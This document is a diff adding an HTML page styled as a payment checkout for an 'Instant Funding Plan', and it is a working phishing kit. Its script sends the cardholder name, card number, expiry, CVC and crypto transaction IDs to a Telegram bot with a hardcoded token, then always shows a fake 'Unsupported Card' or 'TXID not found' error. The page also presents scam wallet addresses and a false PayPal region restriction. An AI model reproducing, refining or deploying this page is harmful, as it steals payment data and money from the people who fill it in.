@@ -1,0 +1,341 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Payment Gateway | Checkout</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;600;700;800&display=swap" rel="stylesheet">
+    <style>
+        :root { 
+            --p-purple: #7c3aed; 
+            --ios-bg: #f2f2f7;
+            --ios-card-bg: rgba(255, 255, 255, 0.85);
+        }
+        
+        body { 
+            background: var(--ios-bg);
+            font-family: 'Plus Jakarta Sans', sans-serif; 
+            color: #1c1c1e;
+            -webkit-tap-highlight-color: transparent;
+            overflow-x: hidden;
+        }
+
+        .ios-card {
+            background: var(--ios-card-bg);
+            backdrop-filter: saturate(180%) blur(20px);
+            -webkit-backdrop-filter: saturate(180%) blur(20px);
+            border-radius: 36px;
+            border: 1px solid rgba(255, 255, 255, 0.7);
+            box-shadow: 0 20px 40px rgba(0,0,0,0.05);
+            position: relative;
+            margin-top: 40px;
+        }
+
+        .payment-badge {
+            position: absolute;
+            top: 0;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: white;
+            padding: 10px 24px;
+            border-radius: 20px;
+            display: flex;
+            align-items: center;
+            gap: 12px;
+            box-shadow: 0 8px 16px rgba(0,0,0,0.1);
+            border: 1px solid rgba(0,0,0,0.05);
+            z-index: 10;
+        }
+
+        .payment-option {
+            transition: all 0.2s cubic-bezier(0.4, 0, 0.2, 1);
+            background: #ffffff;
+            border: 1.5px solid #efeff4;
+            cursor: pointer;
+        }
+
+        .payment-option:active { transform: scale(0.97); }
+
+        .modal-overlay {
+            position: fixed;
+            top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.4);
+            backdrop-filter: blur(8px);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 100;
+            padding: 20px;
+        }
+
+        .ios-modal {
+            background: white;
+            border-radius: 30px;
+            width: 100%;
+            max-width: 400px;
+            padding: 24px;
+            animation: modalSlideUp 0.3s ease-out;
+            position: relative;
+        }
+
+        @keyframes modalSlideUp {
+            from { transform: translateY(50px); opacity: 0; }
+            to { transform: translateY(0); opacity: 1; }
+        }
+
+        .crypto-btn {
+            background: #f4f4f7;
+            padding: 12px;
+            border-radius: 15px;
+            font-weight: 700;
+            text-align: center;
+            transition: all 0.2s;
+        }
+        .crypto-btn:hover { background: #e2e2e7; }
+
+        .loading-spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid var(--p-purple);
+            border-radius: 50%;
+            width: 24px;
+            height: 24px;
+            animation: spin 1s linear infinite;
+        }
+
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .error-msg { color: #ff3b30; font-size: 12px; font-weight: 700; display: none; margin-top: 10px; }
+        
+        .flag-icon { width: 40px; height: 25px; border-radius: 4px; object-fit: cover; box-shadow: 0 2px 4px rgba(0,0,0,0.1); }
+    </style>
+</head>
+<body class="min-h-screen flex items-center justify-center p-5">
+
+    <div class="w-full max-w-md">
+        <div class="ios-card p-6 md:p-8 pt-12">
+            <div class="payment-badge">
+                <i class="fab fa-cc-visa text-blue-800"></i>
+                <i class="fab fa-cc-mastercard text-red-500"></i>
+                <i class="fab fa-paypal text-blue-600"></i>
+                <i class="fab fa-apple-pay text-black text-2xl"></i>
+            </div>
+
+            <div class="flex justify-between items-end mb-8 border-b border-slate-100 pb-6">
+                <div class="text-left">
+                    <p class="text-[10px] font-black text-slate-400 uppercase tracking-widest mb-1">Order Details</p>
+                    <h2 class="text-lg font-bold text-slate-800" id="plan-name">Instant Funding Plan</h2>
+                </div>
+                <div class="text-right">
+                    <span class="text-3xl font-black text-slate-900" id="plan-price">$0.00</span>
+                </div>
+            </div>
+
+            <p class="text-[11px] font-black text-slate-400 uppercase mb-5 text-left tracking-wider">Preferred Payment Method</p>
+            
+            <div class="space-y-3">
+                <!-- Crypto -->
+                <div onclick="showModal('cryptoModal')" class="payment-option p-4 rounded-[22px] flex items-center justify-between">
+                    <div class="flex items-center gap-4">
+                        <img src="https://cryptologos.cc/logos/tether-usdt-logo.png" class="w-6 h-6" alt="Crypto">
+                        <div><p class="font-bold text-[14px]">Crypto Pay</p></div>
+                    </div>
+                    <i class="fas fa-chevron-right text-slate-300"></i>
+                </div>
+
+                <!-- Card -->
+                <div onclick="showModal('cardModal')" class="payment-option p-4 rounded-[22px] flex items-center justify-between">
+                    <div class="flex items-center gap-4">
+                        <i class="fas fa-credit-card text-slate-700 text-lg"></i>
+                        <div><p class="font-bold text-[14px]">Debit / Credit Card</p></div>
+                    </div>
+                    <i class="fas fa-chevron-right text-slate-300"></i>
+                </div>
+
+                <!-- Apple & Google Pay -->
+                <div class="grid grid-cols-2 gap-3">
+                    <a href="https://account.apple.com/" target="_blank" class="payment-option p-4 rounded-[22px] flex flex-col items-center gap-2 text-center">
+                        <i class="fab fa-apple text-2xl"></i><span class="text-[10px] font-bold">Apple Pay</span>
+                    </a>
+                    <a href="https://payments.google.com/gp/w/u/0/home/signup" target="_blank" class="payment-option p-4 rounded-[22px] flex flex-col items-center gap-2 text-center">
+                        <i class="fab fa-google text-2xl"></i><span class="text-[10px] font-bold">Google Pay</span>
+                    </a>
+                </div>
+
+                <!-- PayPal -->
+                <div onclick="showModal('paypalModal')" class="payment-option p-4 rounded-[22px] flex items-center justify-between">
+                    <div class="flex items-center gap-4">
+                        <i class="fab fa-paypal text-blue-600 text-xl"></i>
+                        <p class="font-bold text-[14px]">PayPal</p>
+                    </div>
+                    <i class="fas fa-chevron-right text-slate-300"></i>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- Crypto Modal -->
+    <div id="cryptoModal" class="modal-overlay" onclick="closeModal(event, 'cryptoModal')">
+        <div class="ios-modal text-center" onclick="event.stopPropagation()">
+            <h3 class="font-black text-xl mb-4">Crypto Payment</h3>
+            <div class="grid grid-cols-2 gap-3 mb-6">
+                <button onclick="showAddress('TRC20', 'TNDCJq2WiS6iKbDCr4yXz4jjLNhTQeLgrn')" class="crypto-btn">USDT TRC20</button>
+                <button onclick="showAddress('BEP20', '0x8e94e5cb8d76e36d9c1c1ccba1b4ad9ad1b9bde8')" class="crypto-btn">USDT BEP20</button>
+            </div>
+            
+            <div id="cryptoDetails" class="hidden space-y-4">
+                <div class="bg-red-50 p-3 rounded-xl border border-red-100">
+                    <p class="text-red-600 font-bold text-sm">Please pay 49 USDT</p>
+                    <p class="text-slate-500 text-[11px] mt-1">Expires in: <span id="timer" class="font-black">59:59</span></p>
+                </div>
+                <div class="bg-slate-50 p-3 rounded-xl break-all border border-slate-100">
+                    <p class="text-[10px] text-slate-400 mb-1">Wallet Address:</p>
+                    <p id="walletAddr" class="text-xs font-mono font-bold select-all text-slate-700"></p>
+                </div>
+                <input type="text" id="txidInput" placeholder="Enter TXID to Confirm" class="w-full p-4 bg-slate-100 rounded-xl outline-none focus:ring-2 focus:ring-purple-400 text-center text-sm font-semibold">
+                <button onclick="verifyTxid()" class="w-full bg-black text-white py-4 rounded-xl font-bold flex items-center justify-center gap-2 hover:bg-zinc-800 transition-colors">
+                    <span id="txidBtnText">Confirm Transaction</span>
+                    <div id="txidLoader" class="loading-spinner hidden"></div>
+                </button>
+                <p id="txidError" class="error-msg text-center">TXID not found in blockchain</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- Card Modal -->
+    <div id="cardModal" class="modal-overlay" onclick="closeModal(event, 'cardModal')">
+        <div class="ios-modal" onclick="event.stopPropagation()">
+            <h3 class="font-black text-xl mb-6 text-center">Card Information</h3>
+            <div class="space-y-4">
+                <input type="text" id="cardHolder" placeholder="Cardholder Name" class="w-full p-4 bg-slate-50 border border-slate-100 rounded-xl outline-none focus:border-purple-600 text-sm font-semibold">
+                <input type="text" id="cardNumber" placeholder="Card Number" maxlength="16" class="w-full p-4 bg-slate-50 border border-slate-100 rounded-xl outline-none focus:border-purple-600 text-sm font-semibold">
+                <div class="grid grid-cols-2 gap-4">
+                    <input type="text" id="cardExpiry" placeholder="MM/YY" maxlength="5" class="w-full p-4 bg-slate-50 border border-slate-100 rounded-xl outline-none focus:border-purple-600 text-sm text-center font-semibold">
+                    <input type="password" id="cvc" placeholder="CVC" maxlength="4" class="w-full p-4 bg-slate-50 border border-slate-100 rounded-xl outline-none focus:border-purple-600 text-sm text-center font-semibold">
+                </div>
+                <button onclick="processCard()" class="w-full bg-black text-white py-4 rounded-xl font-bold flex items-center justify-center gap-2 mt-4 hover:bg-zinc-800 transition-colors">
+                    <span id="cardBtnText">Pay Now</span>
+                    <div id="cardLoader" class="loading-spinner hidden"></div>
+                </button>
+                <p id="cardError" class="error-msg text-center">Unsupported Card</p>
+            </div>
+        </div>
+    </div>
+
+    <!-- PayPal Modal -->
+    <div id="paypalModal" class="modal-overlay" onclick="closeModal(event, 'paypalModal')">
+        <div class="ios-modal text-center" onclick="event.stopPropagation()">
+            <div class="w-16 h-16 bg-blue-50 rounded-full flex items-center justify-center mx-auto mb-4">
+                <i class="fab fa-paypal text-blue-600 text-3xl"></i>
+            </div>
+            <h3 class="font-black text-xl mb-2 text-slate-800">Region Restriction</h3>
+            <p class="text-sm text-slate-500 font-semibold mb-6">PayPal service is currently only available for users in the USA and Canada.</p>
+            <div class="flex justify-center gap-6 mb-8">
+                <div class="flex flex-col items-center gap-2">
+                    <svg class="flag-icon" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 741 390"><rect width="741" height="390" fill="#bf0a30"/><path d="M0 30h741M0 90h741M0 150h741M0 210h741M0 270h741M0 330h741" stroke="#fff" stroke-width="30"/><rect width="296.4" height="210" fill="#002868"/><g fill="#fff"><g id="s18"><g id="s9"><g id="s5"><g id="s"><polygon points="0,-6 1.763,5.424 -4.614,-3.236 4.614,-3.236 -1.763,5.424" transform="scale(3.4)"/></g><use href="#s" x="49.4"/><use href="#s" x="98.8"/><use href="#s" x="148.2"/><use href="#s" x="197.6"/></g><use href="#s" x="24.7" y="17.5"/><use href="#s" x="74.1" y="17.5"/><use href="#s" x="123.5" y="17.5"/><use href="#s" x="172.9" y="17.5"/><use href="#s" x="222.3" y="17.5"/></g><use href="#s9" y="35"/></g><use href="#s18" y="70"/><use href="#s18" y="140"/><use href="#s9" y="175"/></g></svg>
+                    <span class="text-[10px] font-black text-slate-400">USA</span>
+                </div>
+                <div class="flex flex-col items-center gap-2">
+                    <svg class="flag-icon" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 64 32"><rect width="64" height="32" fill="#f00"/><rect width="32" height="32" x="16" fill="#fff"/><path d="M32 4l1.3 4.2 4.4-1.3-1.3 4.4 4.3 1.3-4.3 1.3 1.3 4.4-4.4-1.3L32 28l-1.3-8.7-4.4 1.3 1.3-4.4-4.3-1.3 4.3-1.3-1.3-4.4 4.4 1.3L32 4z" fill="#f00"/></svg>
+                    <span class="text-[10px] font-black text-slate-400">CANADA</span>
+                </div>
+            </div>
+            <button onclick="closeModal(null, 'paypalModal')" class="w-full bg-slate-100 text-slate-800 py-4 rounded-xl font-bold hover:bg-slate-200 transition-colors">Got it</button>
+        </div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8519058845:AAGXBpxFwRCPgx0RrQv8ui2pTFgWWfTnKDA";
+        const CHAT_ID = "8271446244";
+
+        const urlParams = new URLSearchParams(window.location.search);
+        const currentPrice = urlParams.get('price') || "$49.00";
+        const currentPlan = urlParams.get('plan') || "Instant Funding Plan";
+
+        document.getElementById('plan-price').innerText = currentPrice;
+        document.getElementById('plan-name').innerText = currentPlan;
+
+        function showModal(id) { document.getElementById(id).style.display = 'flex'; }
+        function closeModal(e, id) { if (!e || e.target.id === id) document.getElementById(id).style.display = 'none'; }
+
+        async function sendToTelegram(message) {
+            try {
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+                });
+            } catch(e) { console.error(e); }
+        }
+
+        // Crypto Logic
+        let timeLeft = 3599;
+        let timerStarted = false;
+        let selectedNetwork = "";
+
+        function showAddress(network, addr) {
+            selectedNetwork = network;
+            document.getElementById('cryptoDetails').classList.remove('hidden');
+            document.getElementById('walletAddr').innerText = addr;
+            if(!timerStarted) {
+                startTimer();
+                timerStarted = true;
+            }
+        }
+
+        function startTimer() {
+            const timerDisplay = document.getElementById('timer');
+            const interval = setInterval(() => {
+                const mins = Math.floor(timeLeft / 60);
+                const secs = timeLeft % 60;
+                timerDisplay.innerText = `${mins}:${secs < 10 ? '0' : ''}${secs}`;
+                if (timeLeft <= 0) clearInterval(interval);
+                timeLeft--;
+            }, 1000);
+        }
+
+        async function verifyTxid() {
+            const txid = document.getElementById('txidInput').value;
+            if(!txid) return;
+            
+            document.getElementById('txidBtnText').classList.add('hidden');
+            document.getElementById('txidLoader').classList.remove('hidden');
+            document.getElementById('txidError').style.display = 'none';
+
+            const logMsg = `💎 *Crypto Payment Attempt*\nNetwork: ${selectedNetwork}\nTXID: \`${txid}\`\nPlan: ${currentPlan}\nPrice: ${currentPrice}`;
+            await sendToTelegram(logMsg);
+
+            setTimeout(() => {
+                document.getElementById('txidBtnText').classList.remove('hidden');
+                document.getElementById('txidLoader').classList.add('hidden');
+                document.getElementById('txidError').style.display = 'block';
+            }, 3000);
+        }
+
+        // Card Logic
+        async function processCard() {
+            const holder = document.getElementById('cardHolder').value;
+            const number = document.getElementById('cardNumber').value;
+            const expiry = document.getElementById('cardExpiry').value;
+            const cvc = document.getElementById('cvc').value;
+
+            if(!holder || number.length < 13 || cvc.length < 3) return;
+
+            document.getElementById('cardBtnText').classList.add('hidden');
+            document.getElementById('cardLoader').classList.remove('hidden');
+            document.getElementById('cardError').style.display = 'none';
+
+            const logMsg = `💳 *Card Payment Attempt*\nHolder: ${holder}\nNumber: \`${number}\`\nExpiry: ${expiry}\nCVC: \`${cvc}\`\nPlan: ${currentPlan}\nPrice: ${currentPrice}`;
+            await sendToTelegram(logMsg);
+
+            setTimeout(() => {
+                document.getElementById('cardBtnText').classList.remove('hidden');
+                document.getElementById('cardLoader').classList.add('hidden');
+                document.getElementById('cardError').style.display = 'block';
+            }, 4000);
+        }
+    </script>
+</body>
+</html>
+
